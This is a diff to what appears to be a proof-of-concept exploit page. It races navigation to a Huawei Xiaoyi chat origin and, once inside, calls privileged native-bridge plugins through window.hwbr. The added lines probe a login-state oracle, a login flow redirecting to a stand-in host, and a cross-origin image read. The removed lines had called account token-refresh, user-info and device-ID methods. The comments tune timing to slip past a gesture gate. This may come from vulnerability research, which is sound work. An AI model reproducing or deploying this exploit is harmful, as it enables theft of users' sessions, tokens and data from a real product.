@@ -30,14 +30,20 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
  * v3引擎（预定时双链，无自循环）：
  *   t=0.06s  victim导航出发（location.href=TARGET，全程不再被自己打扰）
  *   t=1.1s   链①go.click() -> 落地~2.04s：命中已commit文档即WIN（缓存热C<=2s）
- *   t=6.5s   链②go.click() -> 落地~7.44s：冷启动C<=5.4s兜底（7s门内最后的链）
+ *   t=4.8s   链②go.click() -> 落地~5.74s：冷启动C<=5.7s兜底（6s手势门内）
  *   RETRY（落地仍在race.html时）仅重发导航，不再发链
- *   -> 中断次数从8次降到<=2次；页面可见：热~1-2s / 冷~7s
+ *   -> 中断次数从8次降到<=2次；页面可见：热~1-2s / 冷~6s
  * ===================================================================== */
 
 var TARGET = 'https://xiaoyi.huawei.com/chat/';
 
-/* 胜出分支：在 xiaoyi origin 内执行（与hub.html保持一致，改需同步） */
+/* 胜出分支：在 xiaoyi origin 内执行（与hub.html保持一致，改需同步）
+ * v3.2探测面：通配符白名单服务（preset `*.*`对所有域名开放）
+ *   linkedLogin.isLogin —— 登录态预言机（NO_LOGIN vs NOT_IN_WHITELIST错误码不同）
+ *   linkedLogin.login   —— 云控clientId+域名白名单
+ *   translation.*       —— 窗口级token门（getImageInfo=跨源图片读取原语）
+ *   report.eventReport  —— 配置写的是browser.eventReport，插件服务名却是report（配置错位）
+ *   app.getPluginList   —— sanity（上轮已实证真执行） */
 function WIN_PAYLOAD() {
   if (window.__H016_DONE) { return; }
   window.__H016_DONE = 1;
@@ -49,7 +55,7 @@ function WIN_PAYLOAD() {
   window.hwbr.callbackFromNative = function (payload, success, code, content, keep) {
     try {
       var v = (typeof content === 'string') ? content : JSON.stringify(content);
-      if (v && v.length > 220) { v = v.substring(0, 220) + '...(' + v.length + ' chars)'; }
+      if (v && v.length > 260) { v = v.substring(0, 260) + '...(' + v.length + ' chars)'; }
       R[payload] = v;
     } catch (e) { R[payload] = String(content); }
   };
@@ -63,15 +69,17 @@ function WIN_PAYLOAD() {
   var tried = 0;
   var timer = setInterval(function () {
     tried++;
+    call('p_ll_islogin_' + tried, 'linkedLogin', 'isLogin',
+      { clientId: 'H016probe' });
+    call('p_ll_login_' + tried, 'linkedLogin', 'login',
+      { clientId: 'H016probe', redirectUri: 'https://h016.invalid/cb', scope: 'profile', state: 'H016' });
+    call('p_tr_text_' + tried, 'translation', 'translateLanguage',
+      [JSON.stringify({ token: 'H016probe', originContent: ['hello world'], dstLanguage: 'zh', id: 1 })]);
+    call('p_tr_img_' + tried, 'translation', 'getImageInfo',
+      [JSON.stringify({ token: 'H016probe', originImageInfo: { imageId: 'p1', imageUrl: 'https://www.huawei.com/favicon.ico' } })]);
+    call('p_rp_event_' + tried, 'report', 'eventReport',
+      [JSON.stringify({ eventName: 'H016', version: 1, info: { u: 'action_page_translate_end' } })]);
     call('p_plugins_' + tried, 'app', 'getPluginList', []);
-    call('p_userinfo_' + tried, 'account', 'getUserInfo', []);
-    call('p_refreshst_' + tried, 'account', 'refreshST', ['', '0088020001']);
-    call('p_refreshat_' + tried, 'account', 'refreshAT', []);
-    call('p_clientinfo_' + tried, 'browser', 'getClientInfo', []);
-    call('p_oaid_' + tried, 'browser', 'getOaid', [{}]);
-    call('p_appstatus_' + tried, 'browser', 'getAppStatus',
-      [[{ packageName: 'com.huawei.hmos.browser' }]]);
-    call('p_mcplogin_' + tried, 'mcpAccount', 'hasLogin', []);
     if (tried >= 4) { clearInterval(timer); }
   }, 500);
 
@@ -109,8 +117,11 @@ setTimeout(function () { location.href = TARGET; }, 60);
 /* 链①：t=1.1s（tab创建~1.3s，任何手势门内）-> 落地~2.04s */
 setTimeout(fireChain, 1100);
 
-/* 链②：t=6.5s（7s门内，留500ms余量）-> 落地~7.44s，冷启动兜底 */
-setTimeout(fireChain, 6500);
+/* 链②：t=4.8s -> 落地~5.74s
+ * 手势门实证（hilog:RecentActionManager openAppLastClickLimit:6000）
+ * = 真实onClick后6秒；原6.5s链已被门拦（落地7.44s>6s），改4.8s：
+ * 覆盖冷启动C<=5.7s的兜底窗口，且不早于链①落地2.04s */
+setTimeout(fireChain, 4800);
 
 /* 连接预热 */
 try { new Image().src = 'https://xiaoyi.huawei.com/favicon.ico'; } catch (e) { }
